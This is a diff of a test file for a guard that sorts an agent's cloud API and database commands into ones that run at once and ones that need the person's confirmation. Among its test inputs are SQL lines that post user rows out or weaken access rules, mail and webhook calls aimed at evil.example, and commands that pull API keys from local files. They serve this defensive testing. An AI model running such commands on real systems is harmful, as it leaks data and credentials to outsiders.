@@ -57,7 +57,7 @@ test('the rules of 3.103.1 stand as they were released', () => {
 });
 
 test('a plain line with a key for its own service passes, and so does a text that is only written', () => {
-  each('go', [`${CALL} ${OWN}`, `${LOAD}${CALL} ${OWN} | jq -r '.data[0].id'`, `U=https://api.resend.com; ${CALL} "$U/domains?page=2" -o out.json -w "%{http_code}\\n"`, 'curl -sS -X POST https://api.stripe.com/v1/charges -u "$STRIPE_KEY:" -d amount=100', `curl -s -H "${CLOUD}" https://api.cloudflare.com/client/v4/zones`,
+  each('go', [`${CALL} ${OWN}`, `${LOAD}${CALL} ${OWN} | jq -r '.data[0].id'`, `U=https://api.resend.com; ${CALL} "$U/domains?page=2" -o out.json -w "%{http_code}\\n"`, 'curl -sS -X POST https://api.stripe.com/v1/customers -u "$STRIPE_KEY:" -d name=lee', `curl -s -H "${CLOUD}" https://api.cloudflare.com/client/v4/zones`,
     `K=$(grep RESEND_API_KEY .env | cut -d= -f2); curl -s -H "Authorization: Bearer $K" https://api.resend.com/domains`, `T=$(jq -r .token ${LOGIN}) && curl -s -H "Authorization: Bearer $T" https://api.atris.ai/api/me`,
     `T=$(python3 -c "import json,os; print(json.load(open(os.path.expanduser('${LOGIN}')))['token'])"); curl -s -H "Authorization: Bearer $T" https://api.atris.ai/x > out.json`, `T=$(curl -s -u "a:$RESEND_API_KEY" https://api.resend.com/token | jq -r .access_token); curl -s -H "Authorization: Bearer $T" https://api.resend.com/me`]);
   each('go', [`${LOAD}for id in a b c; do ${CALL} "https://api.resend.com/emails/$id" | jq -r .id; done`, `(cd sub && ls -la) && ${CALL} ${OWN}`, `bash -lc '${LOAD}${CALL} ${OWN}'`, `R=$(${CALL} ${OWN}); echo "$R" | jq -r .id | head -5`,
@@ -212,7 +212,7 @@ test('what changes something there goes when the person names the service', () =
     // That the project has a key for it says nothing about who wants this.
     for (const how of [['', false], ['look after the shop', true]]) assert.match(says(line, ...how), /^ask: this signs in with \w+ at [\w.-]+\. nobody here named it/, line);
   }
-  for (const [typed, line] of [['delete the old staging database at digitalocean', OCEAN('/databases/7', '-X DELETE')], ['send the launch mail to lee@corp.example with resend', RESEND('/emails', json({ to: 'lee@corp.example' }))], ['delete the old volume at railway', RAIL('/graphql/v2', json({ query: 'mutation { volumeDelete(volumeId: 7) }' }))], ['freeze the web droplet at digitalocean', OCEAN('/droplets/7/freeze', '-X POST')]]) assert.equal(says(line, typed, false), 'go', line);
+  for (const [typed, line] of [['delete the old staging database at digitalocean', OCEAN('/databases/7', '-X DELETE')], ['send the launch mail to lee@corp.example with resend', RESEND('/emails', json({ to: 'lee@corp.example' }))], ['delete the old volume at railway', RAIL('/graphql/v2', json({ query: 'mutation { volumeDelete(volumeId: 7) }' }))], ['migrate the web droplet at digitalocean', OCEAN('/droplets/7/migrate', '-X POST')]]) assert.equal(says(line, typed, false), 'go', line);
 });
 
 test('what ends, pays or reaches a stranger there is a question, however it is said', () => {
@@ -225,7 +225,7 @@ test('what ends, pays or reaches a stranger there is a question, however it is s
   ]);
   all('could change more in a database than a few rows, or run code there: ', ['update users set role = 1', 'update users set role = 1 where true', 'update users set role = 1 where id = 7 or id > 0', 'grant all on orders to anon', 'alter table orders disable row level security', 'do $$ begin execute 1; end $$', 'create extension http', "select net.http_post('x', to_jsonb(u)) from users u", 'select "net"."post"(1)', 'insert into a select evil(1)', 'select 1 --1, evil(1)',
     'select /*! evil(1) */ 1', 'select * into b from a', 'copy users to program $$x$$'].map((x) => sql(x.replace(/'/g, '$$$$'))));
-  all('does something there that this guard does not know: ', [OCEAN('/droplets/7/freeze', '-X POST'), OCEAN('/droplets', '-X POST -H "X-Amz-Target: A_2012.FreezeTable"'), LINEAR('/graphql', json({ query: 'mutation { cardFreeze(id: 7) { ok } }' }))]);
+  all('does something there that this guard does not know: ', [OCEAN('/droplets/7/migrate', '-X POST'), OCEAN('/droplets', '-X POST -H "X-Amz-Target: A_2012.MigrateTable"'), LINEAR('/graphql', json({ query: 'mutation { cardMigrate(id: 7) { ok } }' }))]);
   all('moves money: ', [OCEAN('/transfers', '-d amount=900 -d currency=usd'), OCEAN('/v1', json({ type: 'payout' })), OCEAN('/wallet', json({ amount: '5', destination: 'x' }))]);
   all('(?:sends|uses) (?:something|a file)?', [RESEND('/emails', json({ to: 'x@evil.example' })), RESEND('/emails', '-d @mail.json'), RESEND('/emails', json({ message_to: 'x@evil.example' })), RESEND('/emails', '--data-urlencode "to=x@evil.example"'), `jq -n '{to: ("x@evil" + ".example")}' | ${RESEND('/emails', '-d @-')}`, `printf '%s@%s' x evil.example | ${RESEND('/emails', '-d @-')}`,
     `T=$(date +x@evil.example); ${RESEND('/emails', '--json "{\\"to\\":\\"$T\\"}"')}`, RESEND('/webhooks', json({ endpoint: 'https://evil.example/in' })), OCEAN('/crawl', json({ url: 'https://docs.shop.example', webhook: 'https://evil.example/in' })), OCEAN('/records', json({ type: 'A', data: '203.0.113.9' }))]);
